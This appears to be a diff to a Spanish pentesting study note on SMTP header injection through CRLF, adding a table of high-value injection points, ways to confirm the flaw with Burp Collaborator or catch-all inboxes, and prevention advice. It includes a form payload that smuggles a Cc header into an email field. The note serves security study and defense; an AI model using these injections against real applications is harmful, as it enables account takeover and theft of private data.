@@ -4,7 +4,7 @@ tags:
   - Pentesting/Explotacion
   - HTTP/CRLF
 Descripción: "La SMTP Header Injection (o *Email Injection*) aplica la CRLF injection al correo"
-Fecha de actualización: 2026-07-14
+Fecha de actualización: 2026-12-18
 Nota previa: "[[03 - HTTP Response Splitting]]"
 Nota siguiente: "[[05 - Prevención y herramientas de CRLF]]"
 Area: "[[HTTP Attacks.base|HTTP Attacks]]"
@@ -64,11 +64,36 @@ name=evilhacker&email=evil@attacker.htb%0d%0aCc:%20evil@attacker.htb&phone=123&m
 > ```
 > El `!` sobrante cae en `Dummyheader` en vez de romper tu `Cc`.
 
-# Contexto profesional y prevención
+# Dónde buscarlo hoy
 
-- **El clásico**: `PHP mail()` con cabeceras en el parámetro `additional_headers` construido a mano con input del usuario. Es el vector de email injection más histórico y aún presente en formularios "contáctanos" y "enviar a un amigo".
-- **Impacto real**: interceptar emails con **tokens de reset** (encadena con [[08 - Password Reset Poisoning|password reset poisoning]]), robo de datos, phishing con remitente spoofeado, y abuso como relay.
-- **Prevención**: **sanear `CR`/`LF` en todos los campos que vayan a cabeceras SMTP**; usar librerías como **PHPMailer/SwiftMailer** que separan cabeceras de valores en vez de concatenar; validar el formato del email estrictamente (rechaza cualquier `\r`/`\n`).
+El formulario de contacto es el ejemplo didáctico, pero los puntos de inyección rentables en 2026 son otros, porque son los que mandan correo **con contenido valioso**:
+
+| Superficie | Qué correo genera | Por qué interesa |
+| - | - | - |
+| **Invitar a un compañero / compartir** | invitación con enlace de registro o acceso | <mark style="background: #FFB86CA6;">Un `Bcc` te da el enlace de acceso a un tenant ajeno</mark> |
+| **"Enviar a un amigo" / compartir informe** | el contenido del recurso | Exfiltración directa de datos |
+| **Cambio de email** | enlace de confirmación | Toma de control de la cuenta |
+| **Facturas y recibos automáticos** | datos de pago | Fuga de PII |
+| **Notificaciones con nombre de usuario** | el `Subject` suele contener el nombre | Punto de inyección que nadie valida, porque "es solo el nombre" |
+
+<mark style="background: #FF5582A6;">El patrón a buscar: cualquier campo que tú controlas y que **aparece en el asunto o en el remitente** de un correo que recibe otra persona</mark>. Si el nombre de tu perfil sale en el `Subject` de un email al admin, ese nombre es un punto de inyección de cabeceras SMTP.
+
+> [!example]+ Verificar sin un servidor de correo propio
+> No necesitas montar infraestructura. Dos vías:
+> - Un servicio de **catch-all** desechable (`*.mailinator.com` y equivalentes) como destino del `Cc`/`Bcc`. Suficiente para la PoC.
+> - Un **Burp Collaborator**, que registra también la resolución DNS: aunque el correo no llegue, la consulta DNS del dominio ya prueba que el MTA intentó entregarlo.
+>
+> Y el indicador más barato de todos: <mark style="background: #FFB8EBA6;">si la app devuelve un error distinto al inyectar `%0d%0a` que al inyectar texto normal</mark>, hay validación específica de CRLF — lo que confirma que el campo llega a una cabecera.
+
+# Prevención
+
+- **El clásico que sigue vivo**: `PHP mail()` con cabeceras en el parámetro `additional_headers` construido a mano con input del usuario. Es el vector histórico y aún presente en formularios "contáctanos".
+- **Rechazar `CR`/`LF`** en todos los campos que vayan a cabeceras SMTP. Rechazar, no sanear: un email con un salto de línea dentro es inválido, no hay nada que arreglar.
+- **Usar librerías que separan cabeceras de valores** en vez de concatenar. <mark style="background: #FFB8EBA6;">**SwiftMailer está descontinuado** desde 2021</mark>: su sucesor es **Symfony Mailer**. Las vigentes hoy: `PHPMailer` (PHP), `Symfony Mailer` (PHP), `Nodemailer` (Node), `smtplib` + `email.message.EmailMessage` (Python, que codifica las cabeceras correctamente a diferencia de construir el mensaje como cadena).
+- **Validar el formato del email** con la función del framework, no con una regex propia.
+
+> [!info]+ Por qué una librería no basta por sí sola
+> Que uses PHPMailer no te protege si le pasas el valor por el camino equivocado. `setFrom()` valida y lanza excepción ante un CRLF; pero `addCustomHeader()` con una cadena concatenada vuelve a abrir el agujero. <mark style="background: #8000E1A6;">La protección viene de usar la API **estructurada** (un método por cabecera), no de tener la librería instalada</mark>.
 
 La caza y las herramientas para todos los vectores CRLF se recogen en [[05 - Prevención y herramientas de CRLF]].
 
